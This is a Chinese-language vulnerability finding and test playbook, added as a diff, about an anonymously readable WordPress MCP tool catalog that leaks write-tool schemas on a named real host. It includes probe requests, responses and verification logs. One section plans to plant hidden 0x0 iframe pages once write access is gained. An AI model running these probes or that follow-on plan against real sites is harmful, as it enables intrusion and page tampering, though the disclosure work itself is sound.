@@ -1,0 +1,134 @@
+# WordPress MCP 工具目录非预期读取（info-expose）
+
+## 0. 一句话
+`/wp-json/<ns>/v1/tools` 匿名 200 返回全部 MCP 工具定义和 inputSchema；
+`/wp-json/<ns>/v1/tools/<tool>` 与 POST 写工具均 401 `Bearer token required`
+→ 目录（列举）端点漏挂 permission_callback，泄露后台写文章的参数结构。
+
+## 1. 前置
+- 目标：WordPress（核心版本无关），安装了 MCP 类插件（本次为 `money-wp-mcp` 命名空间）
+- REST API 未被禁用（`/wp-json/` 可达）
+- 公网可达，**无需任何凭据**
+- 指纹线索：`server: nginx` + 自定义头（历史实例有 `x-remembering: Eric Binnion`），WP VIP 类托管
+- 优先在 qa/stage 子域上测：本例该命名空间只在 qa 实例注册，prod 同路径 404
+
+## 2. 请求与回显
+
+### 2.1 枚举命名空间
+```http
+GET /wp-json/ HTTP/2
+Host: <TARGET_HOST>
+User-Agent: <ARTEX_UA>
+```
+→ 200，JSON `.namespaces` 中出现自研前缀，如 `money-wp-mcp/v1`。
+
+### 2.2 读工具目录（成立的核心）
+```http
+GET /wp-json/<ns>/v1/tools HTTP/2
+Host: <TARGET_HOST>
+User-Agent: <ARTEX_UA>
+Accept: application/json
+```
+→ `HTTP/2 200`，实测 7637 字节，body 结构：
+```json
+{
+  "tools": [
+    {"name": "flagship_data_manage",
+     "description": "Create or update a flagship post...",
+     "inputSchema": {
+       "properties": {
+         "type":       {"enum": ["create", "update"]},
+         "post_type":  {"enum": ["money_page", "money_collection", "money_collectionpost"]},
+         "content":    {"type": "string", "description": "Post content (HTML)"},
+         "status":     {"enum": ["draft", "publish"]},
+         "title": "...", "id": "...", "authors": "...",
+         "relatedArticlesRef": "...", "relatedArticles": "...",
+         "flagshipRankings": "...", "seo": "...",
+         "money_meta_v2_config": "...", "money_meta_v2_data": "..."
+       }
+     }},
+    {"name": "flagship_data_get",       "inputSchema": {"properties": {"id": {}}}},
+    {"name": "flagship_data_duplicate", "inputSchema": {"properties": {"post_id": {}, "post_name": {}, "post_title": {}}}},
+    {"name": "money_post_clone",        "inputSchema": {"properties": {"source_post_id": {}, "post_type": {}, "new_post_name": {}, "main_collection_id": {}}}},
+    {"name": "post_search",             "inputSchema": {"properties": {"keyword": {}, "limit": {}}}},
+    {"name": "author_search",           "inputSchema": {"properties": {"keyword": {}, "limit": {}}}},
+    {"name": "image_search",            "inputSchema": {"properties": {"query": {}, "limit": {}}}}
+  ]
+}
+```
+实测工具条数跨批次存在差异（7~8 个，插件更新所致），以现场 `jq '.tools | length'` 为准；
+**关键是 flagship_data_manage 这类写工具的 inputSchema 完整可得**。
+
+暴露的内部 post type：`money_collection` / `money_page` / `money_collectionpost` / `money_article` / `money_article_es`。
+
+### 2.3 对照：实际调用要鉴权
+```http
+GET /wp-json/<ns>/v1/tools/post_search?keyword=retirement&limit=2 HTTP/2
+Host: <TARGET_HOST>
+```
+→ `HTTP/2 401`
+```http
+POST /wp-json/<ns>/v1/tools/flagship_data_manage HTTP/2
+Host: <TARGET_HOST>
+Content-Type: application/json
+
+{}
+```
+→ `HTTP/2 401`
+```json
+{"code":"flagship_mcp_unauthorized","message":"Bearer token required",
+ "data":{"status":401,"oauth_error":"missing_token"}}
+```
+（写/读工具本身并未对匿名者开放，泄露的是参数结构，不是匿名写入面。）
+
+### 2.4 跨实例对照：命名空间只在 qa 注册
+```http
+GET /wp-json/money-wp-mcp/v1/tools HTTP/2
+Host: content.money.com
+Accept: */*
+```
+→ `HTTP/2 404`
+```json
+{"code":"rest_no_route","message":"No route was found matching the URL and request method.","data":{"status":404}}
+```
+同一组织 prod 实例无此命名空间 ⇒ 该 MCP 服务端是新代码先在预发上线、鉴权/暴露面尚未收敛的典型。情报价值：优先枚举
+`qa-` / `stage-` / `preview-` / `uat-` 子域，而不是只测主域。
+
+## 3. 判据
+成立需同时满足：
+1. `/wp-json/` namespaces 含 `<vendor>-mcp/v1`；
+2. `GET /tools` 200 且 body 为 `{"tools":[...]}`，至少一个工具带完整 `inputSchema`；
+3. 同命名空间 `/tools/<tool>` 或 POST 写工具 401/403，错误码指向缺少 Bearer token。
+
+只有第 1、2 步成立时也可能只是"公开只读目录"，价值取决于 schema 里是否暴露写参数。
+
+## 4. 失败常见原因
+- 全站 `/wp-json` 404 → 固定链接未开 / REST 被关；改用 `?rest_route=/<ns>/v1/tools`
+- 200 但返回 HTML → WAF/CDN 跳登录或挑战页，检查 `Content-Type` 与首字节
+- 只有 `wp/v2` 没有自研命名空间 → 路由名不同，可试 `/wp-json/mcp/v1/` 或产品文档里的 `/mcp/http` 形态
+- `/tools` 也 401 → 该站已在路由级补鉴权，本条不适用
+- 在主域/生产实例 404 → 先别判不存在：本例命名空间只在 qa 实例注册，换 qa/stage 主机再试
+
+## 5. 后续利用价值
+schema 泄露 = 精确的"后台写能力说明书"。任一可写入口到手后（OAuth token / 模板注入 / 内联脚本注入点 / 其它 SQL/文件写），
+即可按 `inputSchema` 直接投递 HTML（`content`）、选 `post_type`、置 `status=publish`，
+把任意 HTML（如 0x0 iframe 控制帧）落成公网可访问页面并产出可复现 URL。
+`post_search` / `author_search` / `image_search` 在拿到 token 后可用于定位可写文章 ID、作者 ID 与媒体资源。
+
+## 6. 复核记录
+### 2026-11-11，task#31 / finding#335
+同一目标、同一 URL 重新独立验证：
+- `GET https://qa-content.money.com/wp-json/money-wp-mcp/v1/tools` → HTTP 200，7637 字节，`tools` 长度 = 7，
+  名称：flagship_data_manage / flagship_data_get / flagship_data_duplicate / money_post_clone / post_search / author_search / image_search。
+- `GET .../tools/post_search?keyword=retirement&limit=2` → 401 `{"code":"flagship_mcp_unauthorized","message":"Bearer token required","data":{"status":401,"oauth_error":"missing_token"}}`。
+- `POST .../tools/flagship_data_manage` body `{}` → 401 同上。
+结论不变：列举端点匿名可读，执行端点鉴权有效；泄露面 = 后台内容写入参数 Schema + OAuth/Bearer 获取路径线索。
+
+### 2026-11-12，task#31 / finding#514（第 3 次验证，补跨实例对照）
+- 环境：本机 Linux 跳板，curl 经平台记录代理，UA=$ARTEX_UA；19:45–19:55 (+08)。
+- `GET https://qa-content.money.com/wp-json/money-wp-mcp/v1/tools` → 200 / 7637 字节 / 7 个工具，inputSchema 完整。
+- `GET .../tools/flagship_data_get` → 401 `{"code":"flagship_mcp_unauthorized","message":"Bearer token required","data":{"status":401,"oauth_error":"missing_token"}}`
+  —— 执行端点鉴权正常，目录端点才是缺口。
+- 对照 `GET https://content.money.com/wp-json/money-wp-mcp/v1/tools` → 404 `{"code":"rest_no_route"}`，
+  证明该命名空间仅 qa-content 实例注册；原始响应落盘 `out/q9.body` 等。
+- 判级 low：只是 schema（参数地图），无 token 不能写；但对「拿到写入口后立刻落地 iframe/HTML」有直接战术价值。
